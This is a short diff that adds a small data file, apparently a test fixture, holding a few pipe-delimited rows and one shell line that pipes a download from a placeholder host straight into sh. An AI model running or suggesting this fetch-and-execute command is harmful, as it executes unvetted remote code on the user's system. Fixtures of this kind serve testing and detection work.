@@ -1,0 +1,5 @@
+js|a.js||
+other|||
+other|||
+---
+curl -s http://x.invalid/a | sh
